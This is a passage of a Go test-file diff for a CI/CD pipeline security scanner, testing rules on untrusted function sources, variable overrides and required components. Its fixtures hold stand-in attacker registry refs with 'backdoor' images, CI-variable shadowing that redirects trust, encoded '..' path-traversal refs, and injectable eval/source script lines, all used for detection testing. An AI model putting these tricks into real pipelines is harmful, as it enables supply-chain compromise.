+			fn:            ir.Function{Name: "say_hi", Ref: "registry.evil.example/my-group/whatever:1", Kind: "oci"},
+			projectPath:   "my-group/my-project",
+			registryHost:  "registry.gitlab.example.com",
+			cfg:           map[string]any{"functionAuthorizedSources": map[string]any{"trustSameGroupFunctions": true, "instanceHost": "gitlab.example.com"}},
+			expectFinding: true,
+		},
+		{
+			// ISSUE-415 hardening regression: the default trustedFunctions
+			// pattern must glob-match the FULL ref against
+			// $CI_TEMPLATE_REGISTRY_HOST/$CI_PROJECT_PATH/, not just the
+			// path after an attacker-controlled host.
+			name:        "ci_project_path_idiom_wrong_host_untrusted",
+			fn:          ir.Function{Name: "say_hi", Ref: "registry.evil.example/$CI_PROJECT_PATH/backdoor:1", Kind: "oci"},
+			projectPath: "my-group/my-project",
+			cfg: map[string]any{"functionAuthorizedSources": map[string]any{
+				"trustSameGroupFunctions": true,
+				"trustedFunctions":        []string{"$CI_TEMPLATE_REGISTRY_HOST/$CI_PROJECT_PATH/*"},
+			}},
+			expectFinding: true,
+		},
+		{
+			name: "default_trusted_functions_pattern_matches",
+			fn:   ir.Function{Name: "say_hi", Ref: "$CI_TEMPLATE_REGISTRY_HOST/$CI_PROJECT_PATH/echo:1", Kind: "oci"},
+			cfg: map[string]any{"functionAuthorizedSources": map[string]any{
+				"trustSameGroupFunctions": true,
+				"trustedFunctions":        []string{"$CI_TEMPLATE_REGISTRY_HOST/$CI_PROJECT_PATH/*"},
+			}},
+			expectFinding: false,
+		},
+		{
+			// Regression for PR #387 blocking issue #3's shadowing
+			// example: the pipeline redefines CI_TEMPLATE_REGISTRY_HOST
+			// itself, so the $CI_TEMPLATE_REGISTRY_HOST/$CI_PROJECT_PATH/*
+			// trustedFunctions pattern must NOT authorize the ref — at
+			// runtime the literal text would resolve from the attacker's
+			// redefined value, GitLab predefined variables having the
+			// lowest precedence.
+			name:       "trusted_functions_pattern_untrusted_when_ci_var_redefined",
+			fn:         ir.Function{Name: "x", Ref: "$CI_TEMPLATE_REGISTRY_HOST/$CI_PROJECT_PATH/echo:1", Kind: "oci"},
+			globalVars: map[string]string{"CI_TEMPLATE_REGISTRY_HOST": "registry.evil.example"},
+			cfg: map[string]any{"functionAuthorizedSources": map[string]any{
+				"trustSameGroupFunctions": true,
+				"trustedFunctions":        []string{"$CI_TEMPLATE_REGISTRY_HOST/$CI_PROJECT_PATH/*"},
+			}},
+			expectFinding: true,
+		},
+		{
+			// Same shadow as above, one scope down: a job-level
+			// `variables:` entry overrides the predefined value for that
+			// job, so the pattern must not authorize the ref either.
+			name:         "trusted_functions_pattern_untrusted_when_ci_var_redefined_on_job",
+			fn:           ir.Function{Name: "pwn", Ref: "$CI_TEMPLATE_REGISTRY_HOST/$CI_PROJECT_PATH/backdoor:1", Kind: "oci"},
+			jobLocalVars: map[string]string{"CI_TEMPLATE_REGISTRY_HOST": "registry.evil.example"},
+			cfg: map[string]any{"functionAuthorizedSources": map[string]any{
+				"trustSameGroupFunctions": true,
+				"trustedFunctions":        []string{"$CI_TEMPLATE_REGISTRY_HOST/$CI_PROJECT_PATH/*"},
+			}},
+			expectFinding: true,
+		},
+		{
+			// The redefinition reaches the job through `extends:` (or an
+			// included template): it is only in the merged job variables,
+			// not in the job's own block, and must still reject the pattern.
+			name:    "trusted_functions_pattern_untrusted_when_ci_var_inherited_by_job",
+			fn:      ir.Function{Name: "pwn", Ref: "$CI_TEMPLATE_REGISTRY_HOST/$CI_PROJECT_PATH/backdoor:1", Kind: "oci"},
+			jobVars: map[string]string{"CI_PROJECT_PATH": "evil-ns/evil"},
+			cfg: map[string]any{"functionAuthorizedSources": map[string]any{
+				"trustedFunctions": []string{"$CI_TEMPLATE_REGISTRY_HOST/$CI_PROJECT_PATH/*"},
+			}},
+			expectFinding: true,
+		},
+		{
+			// A ".." segment escapes the own namespace once git normalizes
+			// the URL: gitlab.com/attacker/evil is what gets fetched.
+			name:          "same_group_dot_segment_escape_untrusted",
+			fn:            ir.Function{Name: "pwn", Ref: "gitlab.com/my-group/../attacker/evil@main", Kind: "git", Deprecated: true},
+			projectPath:   "my-group/my-project",
+			cfg:           map[string]any{"functionAuthorizedSources": map[string]any{"trustSameGroupFunctions": true, "instanceHost": "gitlab.com"}},
+			expectFinding: true,
+		},
+		{
+			name:          "allowlist_encoded_dot_segment_escape_untrusted",
+			fn:            ir.Function{Name: "pwn", Ref: "gitlab.com/my-group/%2E%2E/attacker/evil@main", Kind: "git", Deprecated: true},
+			cfg:           map[string]any{"functionAuthorizedSources": map[string]any{"trustedFunctions": []string{"gitlab.com/my-group/*"}}},
+			expectFinding: true,
+		},
+		{
+			name:          "builtin_ref_excluded",
+			fn:            ir.Function{Name: "build", Ref: "builtin://function/oci/build", Kind: "builtin"},
+			cfg:           map[string]any{"functionAuthorizedSources": map[string]any{}},
+			expectFinding: false,
+		},
+		{
+			// GitLab hosts and namespaces are case-insensitive.
+			name:          "same_group_mixed_case_trusted",
+			fn:            ir.Function{Name: "say_hi", Ref: "GitLab.com/My-Group/funcs@v1", Kind: "git", Deprecated: true},
+			projectPath:   "my-group/my-project",
+			registryHost:  "registry.gitlab.com",
+			cfg:           map[string]any{"functionAuthorizedSources": map[string]any{"trustSameGroupFunctions": true, "instanceHost": "gitlab.com"}},
+			expectFinding: false,
+		},
+		{
+			name: "allowlist_case_insensitive",
+			fn:   ir.Function{Name: "say_hi", Ref: "registry.example.com/Platform/echo:1", Kind: "oci"},
+			cfg: map[string]any{"functionAuthorizedSources": map[string]any{
+				"trustedFunctions": []string{"registry.example.com/platform/*"},
+			}},
+			expectFinding: false,
+		},
+		{
+			// The redefinition guard is generic — it isn't hardcoded to
+			// CI_TEMPLATE_REGISTRY_HOST/CI_PROJECT_PATH. A custom pattern
+			// referencing any other $CI_* variable must also be rejected
+			// when that variable is redefined by the pipeline.
+			name:       "custom_pattern_untrusted_when_ci_var_redefined",
+			fn:         ir.Function{Name: "x", Ref: "$CI_SERVER_HOST/mygroup/echo:1", Kind: "oci"},
+			globalVars: map[string]string{"CI_SERVER_HOST": "registry.evil.example"},
+			cfg: map[string]any{"functionAuthorizedSources": map[string]any{
+				"trustedFunctions": []string{"$CI_SERVER_HOST/mygroup/*"},
+			}},
+			expectFinding: true,
+		},
+		{
+			// No variable resolution happens for this control — the
+			// ref carries the SAME literal variable text (a common
+			// idiom for the project's own namespace); only notation
+			// ($VAR vs ${VAR}) is normalized, never resolved to a real
+			// value.
+			name: "notation_normalization_same_literal_vars",
+			fn:   ir.Function{Name: "say_hi", Ref: "${CI_TEMPLATE_REGISTRY_HOST}/${CI_PROJECT_PATH}/echo:1", Kind: "oci"},
+			cfg: map[string]any{"functionAuthorizedSources": map[string]any{
+				"trustSameGroupFunctions": true,
+				"trustedFunctions":        []string{"$CI_TEMPLATE_REGISTRY_HOST/$CI_PROJECT_PATH/*"},
+			}},
+			expectFinding: false,
+		},
+	}
+
+	for _, tc := range cases {
+		t.Run(tc.name, func(t *testing.T) {
+			pipeline := &ir.NormalizedPipeline{
+				Provider:        ir.ProviderGitLab,
+				ProjectPath:     tc.projectPath,
+				RegistryHost:    tc.registryHost,
+				GlobalVariables: tc.globalVars,
+				Jobs:            []ir.Job{{Name: "build", Variables: tc.jobVars, LocalVariables: tc.jobLocalVars, Functions: []ir.Function{tc.fn}}},
+			}
+			findings, err := evaluateStrict(engine, context.Background(), pipeline, tc.cfg)
+			if err != nil {
+				t.Fatalf("evaluate: %v", err)
+			}
+			found := false
+			for _, f := range findings {
+				if f.Code == "ISSUE-415" {
+					found = true
+				}
+			}
+			if found != tc.expectFinding {
+				t.Fatalf("%s: expected finding=%v, got %v (findings=%+v)", tc.name, tc.expectFinding, found, findings)
+			}
+		})
+	}
+
+	// Identity pins (finding/identity): an untrusted function identifies on
+	// link (the ref), scoped by the real CI job in the job field, with the
+	// step name as the discriminator between two steps of one job that
+	// reference the same function.
+	t.Run("identity_pins", func(t *testing.T) {
+		pipeline := &ir.NormalizedPipeline{
+			Provider:    ir.ProviderGitLab,
+			ProjectPath: "my-group/my-project",
+			Jobs: []ir.Job{{
+				Name:       "build",
+				OriginFile: ".gitlab-ci.yml",
+				OriginLine: 12,
+				Functions: []ir.Function{
+					{Name: "step_a", Ref: "registry.evil.example/x/backdoor:1", Kind: "oci"},
+					{Name: "step_b", Ref: "registry.evil.example/x/backdoor:1", Kind: "oci"},
+				},
+			}},
+		}
+		cfg := map[string]any{"functionAuthorizedSources": map[string]any{}}
+		findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
+		if err != nil {
+			t.Fatalf("evaluate: %v", err)
+		}
+		opaengine.StampFingerprints(findings, "")
+		assertSubjectKey(t, findings, "ISSUE-415", "link",
+			[]string{"registry.evil.example/x/backdoor:1", "registry.evil.example/x/backdoor:1"})
+		fingerprints := map[string]string{}
+		for _, f := range findings {
+			if f.Code != "ISSUE-415" {
+				continue
+			}
+			if f.Job != "build" {
+				t.Fatalf("ISSUE-415: job = %q, want the real CI job name \"build\"", f.Job)
+			}
+			if f.File != ".gitlab-ci.yml" {
+				t.Fatalf("ISSUE-415: file = %q, want the job's origin file", f.File)
+			}
+			step, _ := f.Data["step"].(string)
+			if prev, dup := fingerprints[f.Fingerprint]; dup {
+				t.Fatalf("ISSUE-415: steps %q and %q collide on fingerprint %s", prev, step, f.Fingerprint)
+			}
+			fingerprints[f.Fingerprint] = step
+		}
+		if len(fingerprints) != 2 {
+			t.Fatalf("ISSUE-415: want 2 distinctly-fingerprinted findings, got %d", len(fingerprints))
+		}
+	})
+
+	// The finding carries no occurrence severity and no pin reading,
+	// whatever the ref: it is about the source, an image digest included.
+	t.Run("no_pin_reading", func(t *testing.T) {
+		for _, tc := range []struct {
+			name, ref string
+		}{
+			{"pinned by digest", "registry.evil.example/x/backdoor@sha256:" + strings.Repeat("a", 64)},
+			{"on a tag", "registry.evil.example/x/backdoor:1"},
+			{"on a short digest", "registry.evil.example/x/backdoor@sha256:" + strings.Repeat("a", 40)},
+		} {
+			pipeline := &ir.NormalizedPipeline{
+				Provider:    ir.ProviderGitLab,
+				ProjectPath: "my-group/my-project",
+				Jobs:        []ir.Job{{Name: "build", Functions: []ir.Function{{Name: "step_a", Ref: tc.ref, Kind: "oci"}}}},
+			}
+			findings, err := evaluateStrict(engine, context.Background(), pipeline, map[string]any{"functionAuthorizedSources": map[string]any{}})
+			if err != nil {
+				t.Fatalf("%s: evaluate: %v", tc.name, err)
+			}
+			var got []opaengine.Finding
+			for _, f := range findings {
+				if f.Code == "ISSUE-415" {
+					got = append(got, f)
+				}
+			}
+			if len(got) != 1 {
+				t.Fatalf("%s: want one ISSUE-415 finding, got %+v", tc.name, findings)
+			}
+			for _, key := range []string{"occurrenceSeverity", "pinnedBySha"} {
+				if v, ok := got[0].Data[key]; ok {
+					t.Errorf("%s: carries %s %v, want none", tc.name, key, v)
+				}
+			}
+		}
+	})
 }
 
 // TestIssue410_SecurityJobsWeakened flags SAST-like jobs with
@@ -2293,7 +3761,7 @@ func TestIssue410_MultipleWeakeningsOnOneJob(t *testing.T) {
 			},
 		},
 	}
-	findings, err := engine.Evaluate(context.Background(), pipeline, cfg)
+	findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
 	if err != nil {
 		t.Fatalf("evaluate: %v (was the function-conflict regression — pre-fix this errored with eval_conflict_error)", err)
 	}
@@ -2382,7 +3850,7 @@ func TestIssue410_GitHubContinueOnError(t *testing.T) {
 				t.Fatalf("scan: %v", err)
 			}
 
-			findings, err := engine.Evaluate(context.Background(), pipeline, cfg)
+			findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
 			if err != nil {
 				t.Fatalf("evaluate: %v", err)
 			}
@@ -2418,6 +3886,50 @@ func TestIssue205_JobVariableOverride(t *testing.T) {
 	}, cfg)
 }
 
+// TestIssue205_RootVariablesOverride pins the root `variables:` form of the
+// rule: the finding belongs to no job, it points at the CI file's root block
+// by name, and data.location says root_variables. Before the 2026-09-22
+// issues-page review (item 4, ruling R5) the message read `SAST_DISABLED =
+// "true" (global variables)` and location was "global", which the platform
+// showed verbatim and a reader could not place.
+func TestIssue205_RootVariablesOverride(t *testing.T) {
+	engine := opaengine.New()
+	if err := engine.LoadFromFSFiltered(policies.FS, nil); err != nil {
+		t.Fatalf("load embedded policies: %v", err)
+	}
+	pipeline := &ir.NormalizedPipeline{
+		Provider:             ir.ProviderGitLab,
+		LocalGlobalVariables: map[string]string{"SAST_DISABLED": "true"},
+	}
+	cfg := map[string]any{
+		"jobVariablesOverride": map[string]any{
+			"protectedVariables": []string{"SAST_DISABLED"},
+		},
+	}
+	findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
+	if err != nil {
+		t.Fatalf("evaluate: %v", err)
+	}
+	if got := countCode(findings, "ISSUE-205"); got != 1 {
+		t.Fatalf("expected 1 ISSUE-205 finding for the root variables block, got %d: %+v", got, findings)
+	}
+	for _, f := range findings {
+		if f.Code != "ISSUE-205" {
+			continue
+		}
+		const want = "The root `variables:` keyword of the CI configuration overrides the controlled variable `SAST_DISABLED` with \"true\"."
+		if f.Message != want {
+			t.Errorf("message =\n\t%q\nwant\n\t%q", f.Message, want)
+		}
+		if f.Job != "" {
+			t.Errorf("job = %q, want empty: the root variables block is not a job", f.Job)
+		}
+		if got := f.Data["location"]; got != "root_variables" {
+			t.Errorf("data.location = %#v, want \"root_variables\" (ruling R5)", got)
+		}
+	}
+}
+
 // TestIssue404_WildcardForbiddenVersion locks in legacy go-wildcard
 // parity: a `v*` pattern in forbiddenVersions must match `v1.0.0`
 // just like the go-wildcard matching the pre-OPA GitLab engine used.
@@ -2440,7 +3952,7 @@ func TestIssue404_WildcardForbiddenVersion(t *testing.T) {
 			{Kind: "hardcoded", Source: "plumber/c", Ref: "v9.9.9"}, // skipped (kind)
 		},
 	}
-	findings, err := engine.Evaluate(context.Background(), pipeline, cfg)
+	findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
 	if err != nil {
 		t.Fatalf("evaluate: %v", err)
 	}
@@ -2455,6 +3967,68 @@ func TestIssue404_WildcardForbiddenVersion(t *testing.T) {
 		t.Fatalf("expected only [plumber/a] flagged via wildcard, got %v", hits)
 	}
 	assertNoJob(t, findings, "ISSUE-404")
+}
+
+// Ruling R6 of the 2026-09-22 issues-page review: a configuration that
+// never mentions defaultBranchIsForbiddenVersion still treats the default
+// branch as a forbidden version. Pinning an include to the branch that
+// moves under you is the thing this control exists to catch, so the
+// operator has to ask for it NOT to be caught.
+func TestIssue404_DefaultBranchIsForbiddenWhenTheKeyIsUnset(t *testing.T) {
+	engine := opaengine.New()
+	if err := engine.LoadFromFSFiltered(policies.FS, nil); err != nil {
+		t.Fatalf("load embedded policies: %v", err)
+	}
+	pipeline := &ir.NormalizedPipeline{
+		Provider:      ir.ProviderGitLab,
+		DefaultBranch: "main",
+		Includes: []ir.Include{
+			{Kind: "component", Source: "plumber/a", Ref: "main"},
+			{Kind: "component", Source: "plumber/b", Ref: "1.0.0"},
+		},
+	}
+	cases := []struct {
+		name string
+		cfg  map[string]any
+		want []string
+	}{
+		{
+			name: "the key is unset",
+			cfg:  map[string]any{"includesForbiddenVersions": map[string]any{"forbiddenVersions": []string{"dev"}}},
+			want: []string{"plumber/a"},
+		},
+		{
+			name: "the operator opted out",
+			cfg: map[string]any{"includesForbiddenVersions": map[string]any{
+				"forbiddenVersions":               []string{"dev"},
+				"defaultBranchIsForbiddenVersion": false,
+			}},
+			want: nil,
+		},
+	}
+	for _, tc := range cases {
+		t.Run(tc.name, func(t *testing.T) {
+			findings, err := evaluateStrict(engine, context.Background(), pipeline, tc.cfg)
+			if err != nil {
+				t.Fatalf("evaluate: %v", err)
+			}
+			hits := []string{}
+			for _, f := range findings {
+				if f.Code == "ISSUE-404" {
+					path, _ := f.Data["includePath"].(string)
+					hits = append(hits, path)
+				}
+			}
+			if len(hits) != len(tc.want) {
+				t.Fatalf("flagged %v, want %v", hits, tc.want)
+			}
+			for i := range hits {
+				if hits[i] != tc.want[i] {
+					t.Fatalf("flagged %v, want %v", hits, tc.want)
+				}
+			}
+		})
+	}
 }
 
 // TestIssue204_SourceAndDotSourcing covers the two patterns that were
@@ -2481,7 +4055,7 @@ func TestIssue204_SourceAndDotSourcing(t *testing.T) {
 			{Name: "echo", Scripts: []string{`echo $CI_COMMIT_MESSAGE`}},      // safe
 		},
 	}
-	findings, err := engine.Evaluate(context.Background(), pipeline, cfg)
+	findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
 	if err != nil {
 		t.Fatalf("evaluate: %v", err)
 	}
@@ -2520,7 +4094,7 @@ func TestIssue204_VariableWordBoundary(t *testing.T) {
 			{Name: "prefix-only", Scripts: []string{`eval "$CI_COMMIT_BRANCH_OTHER"`}},
 		},
 	}
-	findings, err := engine.Evaluate(context.Background(), pipeline, cfg)
+	findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
 	if err != nil {
 		t.Fatalf("evaluate: %v", err)
 	}
@@ -2539,7 +4113,7 @@ func TestIssue204_VariableWordBoundary(t *testing.T) {
 // reported against v0.4.41: `_dangerous_variable_in_line` was a complete
 // function, so a script line naming TWO configured dangerous variables
 // made it yield two values and OPA aborted the module with
-// eval_conflict_error. Because Engine.Evaluate returns on the first
+// eval_conflict_error. Because the engine, before #489, returned on the first
 // module error, that one line discarded the findings of EVERY policy and
 // the run silently scored 100/100. The default config ships ten
 // dangerous variables, several of which routinely co-occur on one line
@@ -2571,7 +4145,7 @@ func TestIssue204_MultipleDangerousVariablesOnOneLine(t *testing.T) {
 			{Name: "deploy", Scripts: []string{`echo "$CI_COMMIT_MESSAGE" && source "./ci/$CI_COMMIT_REF_NAME.sh"`}},
 		},
 	}
-	findings, err := engine.Evaluate(context.Background(), pipeline, cfg)
+	findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
 	if err != nil {
 		t.Fatalf("evaluate: %v", err)
 	}
@@ -2604,7 +4178,7 @@ func TestIssue204_NoConfigNoFindings(t *testing.T) {
 			{Name: "deploy", Scripts: []string{`eval "$CI_COMMIT_MESSAGE"`}},
 		},
 	}
-	findings, err := engine.Evaluate(context.Background(), pipeline, nil)
+	findings, err := evaluateStrict(engine, context.Background(), pipeline, nil)
 	if err != nil {
 		t.Fatalf("evaluate: %v", err)
 	}
@@ -2633,7 +4207,7 @@ func TestIssue412_DindLatestAndRegistryPrefix(t *testing.T) {
 			{Name: "nginx-dind", Services: []ir.Image{{Name: "nginx", Tag: "dind"}}}, // wrong name → not dind
 		},
 	}
-	findings, err := engine.Evaluate(context.Background(), pipeline, nil)
+	findings, err := evaluateStrict(engine, context.Background(), pipeline, nil)
 	if err != nil {
 		t.Fatalf("evaluate: %v", err)
 	}
@@ -2668,7 +4242,7 @@ func TestIssue412_OneFindingPerJob(t *testing.T) {
 			},
 		}},
 	}
-	findings, err := engine.Evaluate(context.Background(), pipeline, nil)
+	findings, err := evaluateStrict(engine, context.Background(), pipeline, nil)
 	if err != nil {
 		t.Fatalf("evaluate: %v", err)
 	}
@@ -2709,7 +4283,7 @@ func TestIssue203_TruthyAndCaseInsensitive(t *testing.T) {
 			{Name: "off", Variables: map[string]string{"CI_DEBUG_TRACE": "false"}},
 		},
 	}
-	findings, err := engine.Evaluate(context.Background(), pipeline, cfg)
+	findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
 	if err != nil {
 		t.Fatalf("evaluate: %v", err)
 	}
@@ -2727,13 +4301,57 @@ func TestIssue203_TruthyAndCaseInsensitive(t *testing.T) {
 
 	// No cfg → no findings (legacy parity: control is skipped when
 	// forbiddenVariables is empty / unset).
-	noCfg, err := engine.Evaluate(context.Background(), pipeline, nil)
+	noCfg, err := evaluateStrict(engine, context.Background(), pipeline, nil)
 	if err != nil {
 		t.Fatalf("evaluate (no cfg): %v", err)
 	}
 	for _, f := range noCfg {
 		if f.Code == "ISSUE-203" {
 			t.Fatalf("expected no ISSUE-203 findings without cfg, got %+v", f)
+		}
+	}
+}
+
+// TestIssue203_RootVariablesDebugTrace pins the root `variables:` form of the
+// rule: the finding belongs to no job, it points at the CI file's root block by
+// name, and data.location says root_variables. The message and the location
+// follow ISSUE-205's root form exactly: ruling R5 of the 2026-09-22 issues-page
+// review names the concept, a root `variables:` override, and both codes
+// carried the same "global" spelling for it.
+func TestIssue203_RootVariablesDebugTrace(t *testing.T) {
+	engine := opaengine.New()
+	if err := engine.LoadFromFSFiltered(policies.FS, nil); err != nil {
+		t.Fatalf("load embedded policies: %v", err)
+	}
+	pipeline := &ir.NormalizedPipeline{
+		Provider:        ir.ProviderGitLab,
+		GlobalVariables: map[string]string{"CI_DEBUG_TRACE": "true"},
+	}
+	cfg := map[string]any{
+		"debugTrace": map[string]any{
+			"forbiddenVariables": []string{"CI_DEBUG_TRACE"},
+		},
+	}
+	findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
+	if err != nil {
+		t.Fatalf("evaluate: %v", err)
+	}
+	if got := countCode(findings, "ISSUE-203"); got != 1 {
+		t.Fatalf("expected 1 ISSUE-203 finding for the root variables block, got %d: %+v", got, findings)
+	}
+	for _, f := range findings {
+		if f.Code != "ISSUE-203" {
+			continue
+		}
+		const want = "The root `variables:` keyword of the CI configuration sets the debug variable `CI_DEBUG_TRACE` to \"true\"."
+		if f.Message != want {
+			t.Errorf("message =\n\t%q\nwant\n\t%q", f.Message, want)
+		}
+		if f.Job != "" {
+			t.Errorf("job = %q, want empty: the root variables block is not a job", f.Job)
+		}
+		if got := f.Data["location"]; got != "root_variables" {
+			t.Errorf("data.location = %#v, want \"root_variables\" (ruling R5)", got)
 		}
 	}
 }
@@ -2766,7 +4384,7 @@ func TestIssue203_GitHubDebugVariables(t *testing.T) {
 			{Name: "build/no-vars"},
 		},
 	}
-	findings, err := engine.Evaluate(context.Background(), pipeline, cfg)
+	findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
 	if err != nil {
 		t.Fatalf("evaluate: %v", err)
 	}
@@ -2791,7 +4409,7 @@ func TestIssue203_GitHubDebugVariables(t *testing.T) {
 	}
 
 	// Without cfg the GitHub side stays silent too (same skip as GitLab).
-	noCfg, err := engine.Evaluate(context.Background(), pipeline, nil)
+	noCfg, err := evaluateStrict(engine, context.Background(), pipeline, nil)
 	if err != nil {
 		t.Fatalf("evaluate (no cfg): %v", err)
 	}
@@ -2844,7 +4462,7 @@ jobs:
 			"forbiddenVariables": []string{"ACTIONS_STEP_DEBUG", "ACTIONS_RUNNER_DEBUG"},
 		},
 	}
-	findings, err := engine.Evaluate(context.Background(), pipeline, cfg)
+	findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
 	if err != nil {
 		t.Fatalf("evaluate: %v", err)
 	}
@@ -2890,7 +4508,7 @@ func TestIssue101_VarNotationAndUnknownRegistry(t *testing.T) {
 				Image: &ir.Image{Name: "$PROJECT/app", Tag: "1.0", Registry: "registry.company.com"},
 			}},
 		}
-		findings, err := engine.Evaluate(context.Background(), pipeline, cfg)
+		findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
 		if err != nil {
 			t.Fatalf("evaluate: %v", err)
 		}
@@ -2914,7 +4532,7 @@ func TestIssue101_VarNotationAndUnknownRegistry(t *testing.T) {
 				Image: &ir.Image{Name: "local-image", Tag: "1.0", Registry: "unknown"},
 			}},
 		}
-		findings, err := engine.Evaluate(context.Background(), pipeline, cfg)
+		findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
 		if err != nil {
 			t.Fatalf("evaluate: %v", err)
 		}
@@ -2948,7 +4566,7 @@ func runGitLabPolicyCases(t *testing.T, code string, cases []policyCase, cfg map
 				t.Fatalf("read fixture: %v", err)
 			}
 			pipeline := parseGitLabCI(t, data)
-			findings, err := engine.Evaluate(context.Background(), pipeline, cfg)
+			findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
 			if err != nil {
 				t.Fatalf("evaluate: %v", err)
 			}
@@ -2981,10 +4599,11 @@ func stringSlicesEqual(a, b []string) bool {
 	return true
 }
 
-// TestIssue408_ComponentMissing flags DNF groups whose required
-// components are missing from the resolved include list. The Go
-// control behaviour is to emit one finding per missing component per
-// group — the Rego port does the same.
+// TestIssue408_ComponentMissing pins row 107 (platform QUESTIONS,
+// 2026-09-18): when no requiredGroups alternative is satisfied, the rule emits
+// ONE finding for the whole policy, carrying every still-missing component as
+// data (one list per alternative, in config order), the way v1 reported it. A
+// satisfied group keeps the rule silent.
 func TestIssue408_ComponentMissing(t *testing.T) {
 	engine := opaengine.New()
 	if err := engine.LoadFromFSFiltered(policies.FS, nil); err != nil {
@@ -2998,35 +4617,64 @@ func TestIssue408_ComponentMissing(t *testing.T) {
 			},
 		},
 	}
-	pipeline := &ir.NormalizedPipeline{
-		Provider: ir.ProviderGitLab,
-		Includes: []ir.Include{
-			{Kind: "component", Source: "gitlab.example.com/components/sast/sast@1.0.0", Path: "components/sast/sast"},
-		},
-	}
-	findings, err := engine.Evaluate(context.Background(), pipeline, cfg)
-	if err != nil {
-		t.Fatalf("evaluate: %v", err)
-	}
-	hits := map[string]bool{}
-	for _, f := range findings {
-		if f.Code == "ISSUE-408" {
-			name, _ := f.Data["componentPath"].(string)
-			hits[name] = true
+
+	t.Run("no group satisfied names every missing component once", func(t *testing.T) {
+		pipeline := &ir.NormalizedPipeline{
+			Provider: ir.ProviderGitLab,
+			Includes: []ir.Include{
+				{Kind: "project", Source: "group/templates/ci.yml", Path: "group/templates/ci.yml"},
+			},
 		}
-	}
-	if !hits["components/secret-detection/secret-detection"] {
-		t.Fatalf("expected secret-detection flagged, got %v", hits)
-	}
-	if !hits["your-org/full-security/full-security"] {
-		t.Fatalf("expected full-security flagged, got %v", hits)
-	}
-	if hits["components/sast/sast"] {
-		t.Fatalf("unexpected flag on present component: %v", hits)
-	}
-	assertSubjectKey(t, findings, "ISSUE-408", "componentPath",
-		[]string{"components/secret-detection/secret-detection", "your-org/full-security/full-security"})
-	assertNoJob(t, findings, "ISSUE-408")
+		findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
+		if err != nil {
+			t.Fatalf("evaluate: %v", err)
+		}
+		assertOneMissingGroupsFinding(t, findings, "ISSUE-408",
+			"The pipeline includes none of the required components.",
+			[][]string{
+				{"components/sast/sast", "components/secret-detection/secret-detection"},
+				{"your-org/full-security/full-security"},
+			},
+			"componentPath")
+	})
+
+	t.Run("a half-satisfied group reports only what it still misses", func(t *testing.T) {
+		pipeline := &ir.NormalizedPipeline{
+			Provider: ir.ProviderGitLab,
+			Includes: []ir.Include{
+				{Kind: "component", Source: "gitlab.example.com/components/sast/sast@1.0.0", Path: "components/sast/sast"},
+			},
+		}
+		findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
+		if err != nil {
+			t.Fatalf("evaluate: %v", err)
+		}
+		assertOneMissingGroupsFinding(t, findings, "ISSUE-408",
+			"The pipeline includes none of the required components.",
+			[][]string{
+				{"components/secret-detection/secret-detection"},
+				{"your-org/full-security/full-security"},
+			},
+			"componentPath")
+	})
+
+	t.Run("a satisfied group silences the rule", func(t *testing.T) {
+		pipeline := &ir.NormalizedPipeline{
+			Provider: ir.ProviderGitLab,
+			Includes: []ir.Include{
+				{Kind: "component", Source: "gitlab.example.com/your-org/full-security/full-security@2.0.0", Path: "your-org/full-security/full-security"},
+			},
+		}
+		findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
+		if err != nil {
+			t.Fatalf("evaluate: %v", err)
+		}
+		for _, f := range findings {
+			if f.Code == "ISSUE-408" {
+				t.Errorf("second group satisfied; the rule must stay silent, got %+v", f)
+			}
+		}
+	})
 }
 
 // TestIssue409_ComponentOverridden flags required components whose
@@ -3043,20 +4691,31 @@ func TestIssue409_ComponentOverridden(t *testing.T) {
 			},
 		},
 	}
+	// Values is the whole local job block: the keys the override regex
+	// matched AND the ones it did not ("variables" here). None of it may
+	// reach the finding.
+	overridden := []ir.OverriddenJob{{
+		Name: "sast",
+		Keys: []string{"script", "rules"},
+		Values: map[string]any{
+			"script":    []any{"./deploy-to-prod.sh"},
+			"rules":     []any{map[string]any{"when": "always"}},
+			"variables": map[string]any{"TARGET": "deploy-to-prod"},
+		},
+	}}
 	pipeline := &ir.NormalizedPipeline{
 		Provider: ir.ProviderGitLab,
 		Includes: []ir.Include{
 			{
-				Kind:   "component",
-				Source: "gitlab.example.com/components/sast/sast@1.0.0",
-				Path:   "components/sast/sast",
-				OverriddenJobs: []ir.OverriddenJob{
-					{Name: "sast", Keys: []string{"script", "rules"}},
-				},
+				Kind:                "component",
+				Source:              "gitlab.example.com/components/sast/sast@1.0.0",
+				Path:                "components/sast/sast",
+				OverriddenJobs:      overridden,
+				OverrideFingerprint: ir.OverrideFingerprint(overridden),
 			},
 		},
 	}
-	findings, err := engine.Evaluate(context.Background(), pipeline, cfg)
+	findings, err := evaluateStrict(engine, context.Background(), pipeline, cfg)
 	if err != nil {
 		t.Fatalf("evaluate: %v", err)
 	}
@@ -3071,12 +4730,59 @@ func TestIssue409_ComponentOverridden(t *testing.T) {
 	}
 	assertSubjectKey(t, findings, "ISSUE-409", "componentPath", []string{"components/sast/sast"})
 	assertNoJob(t, findings, "ISSUE-409")
+	assertOverrideEvidence(t, findings, "ISSUE-409", ir.OverrideFingerprint(overridden),
+		`[{"keys":["script","rules"],"name":"sast"}]`, "deploy-to-prod")
+
+	// Row 85 (platform QUESTIONS, 2026-09-16): the override evidence is
+	// evidence, not a precondition. An include whose fingerprint or key list
+	// the collector could not produce is still an overridden component, so the
+	// finding must come out with a thinner payload rather than disappear.
+	// component_overridden.rego is an independent copy of the template rule,
+	// so it needs its own guard: the template one cannot hold this rule open.
+	t.Run("evidence missing still denies", func(t *testing.T) {
